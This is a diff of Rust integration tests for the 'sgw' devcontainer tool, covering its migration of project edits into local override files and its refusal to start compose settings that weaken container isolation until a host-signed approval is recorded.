+        "--- .devcontainer/scripts/post-create.local.sh\n#!/bin/sh\n",
+        "set -e\nmake setup\n",
+        "Nothing was written.",
+    ] {
+        assert!(stdout.contains(want), "missing {want:?} in {stdout}");
+    }
+    // the removal of SGW_BASE, which the project never had, is not one
+    assert!(!stdout.contains("args: !reset"), "{stdout}");
+    assert!(!stdout.contains("services.dev.build.args"), "{stdout}");
+    assert!(!dc.join("Dockerfile.local").exists());
+    assert!(!dc.join("devcontainer.local.json").exists());
+    assert_eq!(
+        std::fs::read_to_string(dc.join("compose.local.yml")).unwrap(),
+        local_before
+    );
+    assert_eq!(
+        std::fs::read_to_string(dir.join("sgw.toml")).unwrap(),
+        toml_before
+    );
+    assert!(
+        !log(&f).contains("config --format json"),
+        "the dry run runs no compose"
+    );
+}
+
+/// `--apply`: compose says the effective settings are the same with the new files, so the
+/// project's files are written and sgw's files count as sgw's; the update then rewrites them.
+#[test]
+fn migrate_apply_writes_the_project_s_files_once_compose_agrees() {
+    let f = fixture();
+    let dir = edited_project(&f, "mig-apply");
+    let dc = dir.join(".devcontainer");
+    let tmp = f._tmp.path().join("host-tmp");
+    std::fs::create_dir_all(&tmp).unwrap();
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--migrate", "--apply"],
+        &[
+            ("FAKE_COMPOSE_JSON", COMPOSE_JSON),
+            ("TMPDIR", tmp.to_str().unwrap()),
+        ],
+    );
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains("the settings are the same with the moved files"),
+        "{stdout}"
+    );
+    // compose was asked about the project's files, the baseline under the new compose.local.yml
+    // and what is written, by absolute path; the trial files are gone
+    let log = log(&f);
+    let configs: Vec<&str> = log
+        .lines()
+        .filter(|l| l.contains("config --format json"))
+        .collect();
+    assert_eq!(configs.len(), 3, "{log}");
+    assert!(
+        configs[0].contains(&format!("-f {}", dc.join("compose.local.yml").display())),
+        "{}",
+        configs[0]
+    );
+    // the new files from a directory of the host's, not the dev-writable workspace
+    for (c, which) in [
+        (configs[1], "/baseline-docker-compose.yml"),
+        (configs[2], "/written-docker-compose.yml"),
+    ] {
+        assert!(
+            c.contains(&format!("{}/sgw-migrate-", tmp.display()))
+                && c.contains(which)
+                && c.contains("/compose.local.yml config"),
+            "{c}"
+        );
+        assert!(
+            !c.contains(&format!("-f {}", dc.join("compose.local.yml").display())),
+            "{c}"
+        );
+    }
+    assert!(configs.iter().all(|c| c.contains("-p sgw-migrate")));
+    let left: Vec<_> = std::fs::read_dir(&tmp).unwrap().collect();
+    assert!(left.is_empty(), "{left:?}");
+    // sgw's files it moved out of are this version's, at the project's tags
+    let compose = std::fs::read_to_string(dc.join("docker-compose.yml")).unwrap();
+    assert!(
+        compose.contains("SGW_BASE: ghcr.io/amakata/sgw-devcontainer-base:"),
+        "{compose}"
+    );
+    assert!(!compose.contains("NEW=1"), "{compose}");
+    assert!(!std::fs::read_to_string(dc.join("Dockerfile"))
+        .unwrap()
+        .contains("RUN echo mine"));
+    let local = std::fs::read_to_string(dc.join("compose.local.yml")).unwrap();
+    assert!(local.contains("- NEW=1"), "{local}");
+    assert!(dc.join("Dockerfile.local").is_file());
+    let steps = std::fs::read_to_string(dc.join("scripts/post-create.local.sh")).unwrap();
+    assert!(
+        steps.starts_with("#!/bin/sh\n") && steps.ends_with("set -e\nmake setup\n"),
+        "{steps}"
+    );
+    let dlocal = std::fs::read_to_string(dc.join("devcontainer.local.json")).unwrap();
+    assert!(dlocal.contains("\"example | Dev\""), "{dlocal}");
+    // sgw's files are sgw's again: update rewrites them, devcontainer.json from the local file
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--offline"], &[]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    assert!(!stdout.contains("edited"), "{stdout}");
+    // what devcontainer.local.json now gives was not confirmed on this host: shown, and asked
+    assert!(
+        stdout.contains("+   \"name\": \"example | Dev\","),
+        "{stdout}"
+    );
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--apply", "--offline"], &[]);
+    assert_eq!(code, Some(1), "{stdout}{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--apply", "--offline", "--accept-local"],
+        &[],
+    );
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    let dcj = std::fs::read_to_string(dc.join("devcontainer.json")).unwrap();
+    assert!(
+        dcj.contains("\"name\": \"example | Dev\"") && dcj.contains("rust-lang.rust-analyzer"),
+        "{dcj}"
+    );
+    assert!(!std::fs::read_to_string(dc.join("Dockerfile"))
+        .unwrap()
+        .contains("RUN echo mine"));
+    let (_, stdout, _) = migrate(&f, &dir, &["update", "--offline"], &[]);
+    assert!(stdout.contains("Everything is up to date."), "{stdout}");
+    let (_, stdout, _) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert!(stdout.contains("nothing to move"), "{stdout}");
+}
+
+/// `--apply` writes nothing when compose reads the new files otherwise than the old ones, or
+/// cannot read them; the trial files go either way.
+#[test]
+fn migrate_apply_stops_when_compose_disagrees_or_cannot_say() {
+    let f = fixture();
+    let dir = edited_project(&f, "mig-differs");
+    let dc = dir.join(".devcontainer");
+    let toml_before = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    let after = COMPOSE_JSON.replace("\"NEW\":\"1\",", "");
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--migrate", "--apply"],
+        &[
+            ("FAKE_COMPOSE_JSON", COMPOSE_JSON),
+            ("FAKE_COMPOSE_JSON_AFTER", &after),
+        ],
+    );
+    assert_eq!(code, Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("would differ from the project's here"),
+        "{stderr}"
+    );
+    assert!(
+        stderr
+            .lines()
+            .any(|l| l == "  services.dev.environment.NEW"),
+        "{stderr}"
+    );
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
+    assert!(!dc.join("Dockerfile.local").exists());
+    assert_eq!(
+        std::fs::read_to_string(dir.join("sgw.toml")).unwrap(),
+        toml_before
+    );
+    // the Dockerfile it moves and SGW_BASE are the differences meant
+    let moved = COMPOSE_JSON.replace(
+        "\"dockerfile\":\"Dockerfile\"}",
+        "\"dockerfile\":\"Dockerfile.local\",\"args\":{\"SGW_BASE\":\"ghcr.io/amakata/sgw-devcontainer-base:0.3.1\"}}",
+    );
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--migrate", "--apply"],
+        &[
+            ("FAKE_COMPOSE_JSON", COMPOSE_JSON),
+            ("FAKE_COMPOSE_JSON_AFTER", &moved),
+        ],
+    );
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    // compose that cannot be run
+    let dir = edited_project(&f, "mig-nocompose");
+    let tmp = f._tmp.path().join("host-tmp-fail");
+    std::fs::create_dir_all(&tmp).unwrap();
+    let (code, _, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--migrate", "--apply"],
+        &[
+            ("FAKE_COMPOSE_FAIL", "1"),
+            ("TMPDIR", tmp.to_str().unwrap()),
+        ],
+    );
+    assert_eq!(code, Some(1));
+    assert!(
+        stderr.contains("Could not compare the effective compose settings"),
+        "{stderr}"
+    );
+    assert!(!dir.join(".devcontainer/Dockerfile.local").exists());
+    assert_eq!(std::fs::read_dir(&tmp).unwrap().count(), 0);
+}
+
+/// A project still on 0.3.1's compose file, with sgw.toml's record of it: its edit is read
+/// against 0.3.1's template, so what sgw changed since (the Web UI published on the loopback
+/// only) is not moved as the project's; a change both made is listed and the file not moved;
+/// and without a record that matches, only additions move.
+#[test]
+fn migrate_reads_an_edit_against_the_template_the_project_was_given() {
+    let f = fixture();
+    let old = std::fs::read_to_string(
+        Path::new(env!("CARGO_MANIFEST_DIR")).join("templates/history/0.3.1/docker-compose.yml"),
+    )
+    .unwrap();
+    // 0.3.1 published the Web UI on every interface; this version does not
+    assert!(old.contains("      - \"8080:8080\"\n"));
+    let project = |name: &str, compose: &str, recorded: &str| -> PathBuf {
+        let dir = f._tmp.path().join(name);
+        assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+            .output()
+            .unwrap()
+            .status
+            .success());
+        std::fs::write(dir.join(".devcontainer/docker-compose.yml"), compose).unwrap();
+        // sgw.toml as 0.3.1 wrote it: one version, and the sha of each file
+        let toml_path = dir.join("sgw.toml");
+        let toml = std::fs::read_to_string(&toml_path).unwrap();
+        let mut out = String::from("version = \"0.3.1\"\n\n[files]\n");
+        let mut in_files = false;
+        for line in toml.lines() {
+            if line.starts_with('[') {
+                in_files = line == "[files]";
+            } else if !in_files || line.is_empty() {
+                continue;
+            } else if line.starts_with("\".devcontainer/docker-compose.yml\" = ") {
+                out.push_str(&format!(
+                    "\".devcontainer/docker-compose.yml\" = \"{recorded}\"\n"
+                ));
+            } else {
+                out.push_str(line);
+                out.push('\n');
+            }
+        }
+        std::fs::write(&toml_path, out).unwrap();
+        dir
+    };
+    let edited = old
+        .replace(
+            "      - NODE_OPTIONS=--max-old-space-size=4096\n",
+            "      - NODE_OPTIONS=--max-old-space-size=4096\n      - NEW=1\n",
+        )
+        .replace("    dns:\n      - 127.0.0.1\n", "");
+    let tmp = f._tmp.path().join("host-tmp-3way");
+    std::fs::create_dir_all(&tmp).unwrap();
+    let env = [
+        ("FAKE_COMPOSE_JSON", COMPOSE_JSON),
+        ("TMPDIR", tmp.to_str().unwrap()),
+    ];
+
+    // the record matches 0.3.1's template: the project's two edits move, sgw's port does not
+    let dir = project("mig-3way", &edited, &sha(&old));
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    for want in [
+        "      services.dev.environment: added — moved",
+        "      ⚠ services.dev.dns: removed — removed again (!reset)",
+    ] {
+        assert!(stdout.contains(want), "missing {want:?} in {stdout}");
+    }
+    assert!(!stdout.contains("sekimore-gw.ports"), "{stdout}");
+    assert!(!stdout.contains("SGW_BASE"), "{stdout}");
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--migrate", "--apply"], &env);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    let dc = dir.join(".devcontainer");
+    let local = std::fs::read_to_string(dc.join("compose.local.yml")).unwrap();
+    assert!(
+        local.contains("- NEW=1") && local.contains("dns: !reset"),
+        "{local}"
+    );
+    assert!(!local.contains("8080"), "{local}");
+    // sgw's file is this version's at the project's tags (the gateway's from this file, the
+    // base's from the Dockerfile): the loopback port, SGW_BASE
+    let compose = std::fs::read_to_string(dc.join("docker-compose.yml")).unwrap();
+    assert!(
+        compose.contains("      - \"127.0.0.1:8080:8080\"\n"),
+        "{compose}"
+    );
+    assert!(compose.contains("sekimore-gw:0.3.1\n"), "{compose}");
+    assert!(
+        compose.contains("SGW_BASE: ghcr.io/amakata/sgw-devcontainer-base:"),
+        "{compose}"
+    );
+    // compared against 0.3.1's template under the new compose.local.yml
+    let log = log(&f);
+    let baseline = log
+        .lines()
+        .find(|l| l.contains("/baseline-docker-compose.yml"))
+        .expect("the baseline compared");
+    assert!(baseline.contains("/compose.local.yml config"), "{baseline}");
+    // recorded as written: the sha of the file on disk, which a later sgw reads as sgw's
+    let toml = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    assert!(
+        toml.contains(&format!(
+            "\".devcontainer/docker-compose.yml\" = \"{}\"",
+            sha(&compose)
+        )),
+        "{toml}"
+    );
+    let (_, stdout, _) = migrate(&f, &dir, &["update", "--offline"], &[]);
+    assert!(!stdout.contains("edited"), "{stdout}");
+
+    // the port narrowed by the project as sgw did since: neither its change nor a conflict
+    let same = edited.replace(
+        "      - \"8080:8080\"\n",
+        "      - \"127.0.0.1:8080:8080\"\n",
+    );
+    let dir = project("mig-3way-same", &same, &sha(&old));
+    let (code, stdout, _) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0));
+    assert!(!stdout.contains("sekimore-gw.ports"), "{stdout}");
+    assert!(!stdout.contains("stays an edit"), "{stdout}");
+    assert!(!stdout.contains("ports: !override"), "{stdout}");
+
+    // links dev left in the workspace: replaced, never written through; a directory that is a
+    // link stops --apply before anything is written
+    let dir = project("mig-3way-links", &edited, &sha(&old));
+    let dc = dir.join(".devcontainer");
+    let outside = f._tmp.path().join("outside-host-file");
+    std::fs::remove_file(dc.join("compose.local.yml")).unwrap();
+    std::os::unix::fs::symlink(&outside, dc.join("compose.local.yml")).unwrap();
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--migrate", "--apply"], &env);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    assert!(!outside.exists(), "written through a link");
+    assert!(!std::fs::symlink_metadata(dc.join("compose.local.yml"))
+        .unwrap()
+        .file_type()
+        .is_symlink());
+    let dir = project("mig-3way-linkdir", &edited, &sha(&old));
+    let dc = dir.join(".devcontainer");
+    let elsewhere = f._tmp.path().join("elsewhere-scripts");
+    std::fs::rename(dc.join("scripts"), &elsewhere).unwrap();
+    std::os::unix::fs::symlink(&elsewhere, dc.join("scripts")).unwrap();
+    let toml_before = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    let (code, _, stderr) = migrate(&f, &dir, &["update", "--migrate", "--apply"], &env);
+    assert_eq!(code, Some(1), "{stderr}");
+    assert!(
+        stderr.contains(".devcontainer/scripts is a link"),
+        "{stderr}"
+    );
+    assert_eq!(
+        std::fs::read_to_string(dir.join("sgw.toml")).unwrap(),
+        toml_before
+    );
+
+    // the port changed by the project too: listed, and the file not moved at all
+    let both = edited.replace("      - \"8080:8080\"\n", "      - \"0.0.0.0:8080:8080\"\n");
+    let dir = project("mig-3way-both", &both, &sha(&old));
+    let (code, stdout, _) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stdout
+            .contains("⚠ services.sekimore-gw.ports: changed by you and by sgw since — NOT moved"),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains(".devcontainer/docker-compose.yml stays an edit of sgw's file"),
+        "{stdout}"
+    );
+    assert!(
+        !stdout.contains("--- .devcontainer/compose.local.yml"),
+        "{stdout}"
+    );
+
+    // a record that is not 0.3.1's template (sgw.toml is in the workspace): no baseline, so
+    // sgw's port reads as a change that may be sgw's, and nothing of the file moves
+    let dir = project("mig-3way-norecord", &edited, &sha("not the template"));
+    let (code, stdout, _) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stdout.contains("⚠ services.sekimore-gw.ports: NOT moved: sgw.toml does not say"),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("⚠ services.dev.dns: NOT moved: sgw.toml does not say"),
+        "{stdout}"
+    );
+    // an addition too: it could be a key sgw has since removed
+    assert!(
+        stdout.contains("      services.dev.environment: NOT moved: sgw.toml does not say"),
+        "{stdout}"
+    );
+    assert!(!stdout.contains("!reset"), "{stdout}");
+    assert!(!stdout.contains("NEW=1"), "{stdout}");
+    let local_before = std::fs::read_to_string(dir.join(".devcontainer/compose.local.yml")).ok();
+    let (code, _, _) = migrate(&f, &dir, &["update", "--migrate", "--apply"], &env);
+    assert_eq!(code, Some(0));
+    assert_eq!(
+        std::fs::read_to_string(dir.join(".devcontainer/docker-compose.yml")).unwrap(),
+        edited,
+        "a file not moved is left as it is"
+    );
+    assert_eq!(
+        std::fs::read_to_string(dir.join(".devcontainer/compose.local.yml")).ok(),
+        local_before,
+        "nothing of it reaches compose.local.yml"
+    );
+}
+
+/// What it cannot move is said and left; a Dockerfile.local already there stops `--apply`.
+#[test]
+fn migrate_lists_what_it_cannot_move() {
+    let f = fixture();
+    let dir = f._tmp.path().join("mig-none");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let (code, stdout, _) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stdout.contains("No file of sgw's is edited: nothing to move."),
+        "{stdout}"
+    );
+    let dc = dir.join(".devcontainer");
+    let squid = dc.join("config/squid/squid.conf.template");
+    let text = std::fs::read_to_string(&squid).unwrap();
+    std::fs::write(&squid, format!("{text}# mine\n")).unwrap();
+    let pc = dc.join("scripts/post-create.sh");
+    let text = std::fs::read_to_string(&pc).unwrap();
+    std::fs::write(&pc, text.replacen("set -e\n", "set -e\necho early\n", 1)).unwrap();
+    let df = dc.join("Dockerfile");
+    let text = std::fs::read_to_string(&df).unwrap();
+    std::fs::write(&df, format!("{text}RUN echo mine\n")).unwrap();
+    std::fs::write(
+        dc.join("Dockerfile.local"),
+        "ARG SGW_BASE\nFROM ${SGW_BASE}\n",
+    )
+    .unwrap();
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains(".devcontainer/config/squid/squid.conf.template: NOT moved — nothing of the project's replaces it"),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains(
+            ".devcontainer/scripts/post-create.sh: changed elsewhere than at its end — NOT moved"
+        ),
+        "{stdout}"
+    );
+    assert!(
+        stderr.contains(".devcontainer/Dockerfile.local is there already"),
+        "{stderr}"
+    );
+    let (code, _, stderr) = migrate(&f, &dir, &["update", "--migrate", "--apply"], &[]);
+    assert_eq!(code, Some(1));
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
+    assert!(!log(&f).contains("config --format json"));
+}
+
+/// What compose is compared on: only the compose file the change moves out of takes this
+/// version's template; an unedited one (an older release's, which `update` rewrites anyway) is
+/// read as it is, so sgw's own changes since are not taken for the project's.
+#[test]
+fn migrate_compares_an_unedited_compose_as_it_is() {
+    let f = fixture();
+    let dir = f._tmp.path().join("mig-dfonly");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let dc = dir.join(".devcontainer");
+    // an older release's compose, as that release recorded it: not an edit
+    let compose = dc.join("docker-compose.yml");
+    let older = std::fs::read_to_string(&compose)
+        .unwrap()
+        .replace("\"127.0.0.1:8080:8080\"", "\"8080:8080\"");
+    std::fs::write(&compose, &older).unwrap();
+    record(&dir, ".devcontainer/docker-compose.yml", &sha(&older));
+    let df = dc.join("Dockerfile");
+    let text = std::fs::read_to_string(&df).unwrap();
+    std::fs::write(&df, format!("{text}RUN echo mine\n")).unwrap();
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--migrate", "--apply"],
+        &[("FAKE_COMPOSE_JSON", COMPOSE_JSON)],
+    );
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    let log = log(&f);
+    let after = log
+        .lines()
+        .filter(|l| l.contains("config --format json"))
+        .nth(1)
+        .unwrap_or_else(|| panic!("{log}"))
+        .to_string();
+    assert!(
+        after.contains(&format!("-f {}", compose.display())),
+        "the project's own compose file: {after}"
+    );
+}
+
+/// A change devcontainer.local.json cannot carry (a protected setting) is listed, the rest moves,
+/// and the file stays an edit: the next update stops on it instead of dropping it.
+#[test]
+fn migrate_leaves_a_file_with_an_unmoved_change_as_an_edit() {
+    let f = fixture();
+    let dir = f._tmp.path().join("mig-protected");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let dcj = dir.join(".devcontainer/devcontainer.json");
+    let text = std::fs::read_to_string(&dcj).unwrap();
+    std::fs::write(
+        &dcj,
+        text.replace(
+            "\"sgw-sample | Secure Dev Environment\"",
+            "\"example | Dev\"",
+        )
+        .replace(
+            "\"postStartCommand\": \"sgw-post-start\"",
+            "\"postStartCommand\": \"sgw-post-start && make\"",
+        ),
+    )
+    .unwrap();
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--migrate", "--apply"], &[]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains("postStartCommand: changed — NOT moved"),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains(".devcontainer/devcontainer.json stays an edit of sgw's file"),
+        "{stdout}"
+    );
+    assert!(
+        std::fs::read_to_string(dir.join(".devcontainer/devcontainer.local.json"))
+            .unwrap()
+            .contains("example | Dev")
+    );
+    let (code, _, stderr) = migrate(&f, &dir, &["update", "--apply", "--offline"], &[]);
+    assert_eq!(code, Some(1), "{stderr}");
+    assert!(
+        stderr.contains(".devcontainer/devcontainer.json"),
+        "{stderr}"
+    );
+    assert!(std::fs::read_to_string(&dcj).unwrap().contains("&& make"));
+}
+
+/// A project whose sgw.toml is from before #740 (one top-level version): the migration writes the
+/// pinned shape, and the update after it goes through.
+#[test]
+fn migrate_on_a_project_from_before_the_pin() {
+    let f = fixture();
+    let dir = f._tmp.path().join("mig-legacy");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    legacy_toml(&dir, env!("CARGO_PKG_VERSION"));
+    let df = dir.join(".devcontainer/Dockerfile");
+    let text = std::fs::read_to_string(&df).unwrap();
+    std::fs::write(&df, format!("{text}RUN echo mine\n")).unwrap();
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--migrate", "--apply"],
+        &[("FAKE_COMPOSE_JSON", COMPOSE_JSON)],
+    );
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    let toml = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    assert!(toml.contains("[sekimore]\nversion = "), "{toml}");
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--apply", "--offline"], &[]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    let (_, stdout, _) = migrate(&f, &dir, &["update", "--offline"], &[]);
+    assert!(stdout.contains("Everything is up to date."), "{stdout}");
+}
+
+// ---- #741: compose settings that weaken isolation -------------------------------------------
+
+/// Real `docker compose config --format json` (Compose 5.8.1) of an `sgw init` project:
+/// sgw's own files, and with a compose.local.yml that weakens isolation (paths rewritten to
+/// /home/user/proj). relay/src/host/approvals.rs's tests say which settings each holds.
+fn compose_fixture(name: &str) -> String {
+    std::fs::read_to_string(
+        Path::new(env!("CARGO_MANIFEST_DIR"))
+            .join("tests/fixtures/compose")
+            .join(name),
+    )
+    .unwrap()
+}
+
+/// `sgw <args>` against a stack whose compose is `merged` and sgw's own files the baseline.
+fn unsafe_cmd(f: &Fixture, args: &[&str], merged: &str) -> Command {
+    let mut c = sgw(f, args);
+    c.env("FAKE_BASELINE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_COMPOSE_JSON", compose_fixture(merged))
+        // the sidecar the baseline declares gets a container of its own when recreated
+        .env("FAKE_PER_SERVICE", "1")
+        .env("USER", "alice");
+    c
+}
+
+/// The hash (24 digits) after `--approve` in what sgw said.
+fn approve_hash(said: &str) -> String {
+    let at = said.find("--approve ").expect(said) + "--approve ".len();
+    said[at..]
+        .split_whitespace()
+        .next()
+        .unwrap_or_default()
+        .to_string()
+}
+
+/// The one-shot container's argv, as the fake logged it, for `approvals <sub>`.
+fn oneshot_line(log: &str, sub: &str) -> Option<String> {
+    log.lines()
+        .find(|l| l.starts_with("run --rm") && l.contains(&format!(" approvals {sub} ")))
+        .map(str::to_string)
+}
+
+fn hex_of(bytes: &[u8]) -> String {
+    bytes.iter().map(|b| format!("{b:02x}")).collect()
+}
+
+/// The whole hash an `approvals add` was given.
+fn added_hash(log: &str) -> String {
+    let add = oneshot_line(log, "add").expect(log);
+    add.split(" --hash ").nth(1).unwrap()[..64].to_string()
+}
+
+/// The hash of `merged`'s unsafe settings, approved in `f` (recorded through `--approve`, and
+/// kept by the fake's database for the runs after); the log starts again afterwards.
+fn approved_hash(f: &Fixture, merged: &str) -> String {
+    let out = unsafe_cmd(f, &["recreate", "--no-unlock"], merged)
+        .output()
+        .unwrap();
+    let h = approve_hash(&text(&out).1);
+    let out = unsafe_cmd(f, &["recreate", "--no-unlock", "--approve", &h], merged)
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    let full = added_hash(&log(f));
+    fresh_log(f);
+    full
+}
+
+/// The fake's log and what it keeps of the runs so far started again, but the approvals.
+fn fresh_log(f: &Fixture) {
+    std::fs::write(&f.log, "").unwrap();
+    for kept in ["acted", "gen"] {
+        let _ = std::fs::remove_file(format!("{}.{kept}", f.log.display()));
+    }
+}
+
+#[test]
+fn recreate_with_unsafe_settings_and_no_terminal_refuses_and_says_how_to_approve() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    for l in [
+        "Compose settings that weaken isolation, against sgw's own files (",
+        "  - sekimore-gw ports {\"host_ip\":\"127.0.0.1\",\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8080\",\"target\":8080}\n  + sekimore-gw ports {\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8090\",\"target\":8080}\n",
+        "  + dev volumes /var/run/docker.sock:/var/run/docker.sock:rw\n",
+        "  + sekimore-gw environment SEKIMORE_DB_PATH=/elsewhere/db\n",
+        "Nothing was done. Approve them with: sgw recreate --no-unlock --approve ",
+    ] {
+        assert!(stderr.contains(l), "{l}: {stderr}");
+    }
+    assert!(!stdout.contains("+ "), "the diff goes to stderr: {stdout}");
+    let log = log(&f);
+    assert!(!log.contains(" up -d"), "{log}");
+    assert!(!log.lines().any(|l| l.starts_with("pull ")), "{log}");
+    // the approvals were read from the baseline's volume, by the baseline's image, pulled; and
+    // nothing was recorded
+    assert_eq!(
+        oneshot_line(&log, "list").expect(&log),
+        "run --rm --pull never --network none --entrypoint sekimore-relay \
+         -v gateway-data-sgw-sample:/data ghcr.io/amakata/sekimore-gw@sha256:feed \
+         approvals list --json --db /data/security_gateway.db"
+    );
+    assert!(oneshot_line(&log, "add").is_none(), "{log}");
+    // what was seen is written for the Web UI, with the settings on stdin
+    let observe = oneshot_line(&log, "observe").expect(&log);
+    assert!(
+        observe.starts_with("run --rm -i --pull never --network none ")
+            && observe.contains(" approvals observe --project proj --hash "),
+        "{observe}"
+    );
+    assert!(
+        log.contains("STDIN: [\"+ ") && log.contains("\"+ tool network_mode host\""),
+        "{log}"
+    );
+}
+
+#[test]
+fn approve_records_the_settings_and_goes_on_and_the_next_run_asks_nothing() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let h = approve_hash(&text(&out).1);
+    let out = unsafe_cmd(
+        &f,
+        &["recreate", "--no-unlock", "--approve", &h],
+        "unsafe-a.json",
+    )
+    .output()
+    .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains(&format!(
+            "Approved ({}); recorded in the gateway's data volume.",
+            &h[..12]
+        )),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("  + sekimore-gw cap_add \"SYS_PTRACE\""),
+        "{stdout}"
+    );
+    let log = log(&f);
+    let add = oneshot_line(&log, "add").expect(&log);
+    assert!(
+        add.starts_with(
+            "run --rm -i --pull never --network none --entrypoint sekimore-relay \
+             -v gateway-data-sgw-sample:/data ghcr.io/amakata/sekimore-gw@sha256:feed \
+             approvals add --hash "
+        ),
+        "{add}"
+    );
+    assert!(
+        add.ends_with(
+            " --by alice --project proj --audit /data/relay/audit.jsonl \
+             --db /data/security_gateway.db"
+        ),
+        "{add}"
+    );
+    // signed by the host: 64 hex digits, from a key of the host's own (0600, outside the project)
+    let mac = add
+        .split(" --mac ")
+        .nth(1)
+        .unwrap()
+        .split(' ')
+        .next()
+        .unwrap();
+    assert_eq!(mac.len(), 64, "{add}");
+    let key = f._tmp.path().join("host-config/sgw/approvals.key");
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let meta = std::fs::metadata(&key).unwrap();
+        assert_eq!(meta.permissions().mode() & 0o777, 0o600);
+        assert_eq!(meta.len(), 32);
+    }
+    assert!(
+        !log.contains(&hex_of(&std::fs::read(&key).unwrap())),
+        "the key never leaves the host"
+    );
+    let full = added_hash(&log);
+    assert!(full.starts_with(&h));
+    // the settings on stdin, as a JSON list
+    let stdin = log
+        .lines()
+        .skip_while(|l| !l.contains(" approvals add "))
+        .find(|l| l.starts_with("STDIN: "))
+        .unwrap();
+    let settings: Vec<String> = serde_json::from_str(&stdin["STDIN: ".len()..]).unwrap();
+    assert!(settings.contains(
+        &"+ sekimore-gw ports {\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8090\",\"target\":8080}"
+            .to_string()
+    ));
+    // the approval, then the recreate
+    let at_add = log.find(" approvals add ").unwrap();
+    let at_up = log.find(" up -d --force-recreate").expect(&log);
+    assert!(at_add < at_up, "{log}");
+
+    // approved already: no question, no --approve
+    fresh_log(&f);
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains(&format!(
+            "Compose settings that weaken isolation: approved ({}).",
+            &h[..12]
+        )),
+        "{stdout}"
+    );
+    assert!(!stdout.contains("+ sekimore-gw"), "{stdout}");
+    assert!(!stderr.contains("Approve them"), "{stderr}");
+    assert!(oneshot_line(&crate::log(&f), "add").is_none());
+}
+
+#[test]
+fn an_approval_on_another_volume_than_sgws_is_not_one() {
+    // compose.local.yml puts the gateway's /data on other-data, which holds an approval of
+    // exactly these settings: sgw reads the baseline's volume, finds none, and asks
+    let f = fixture();
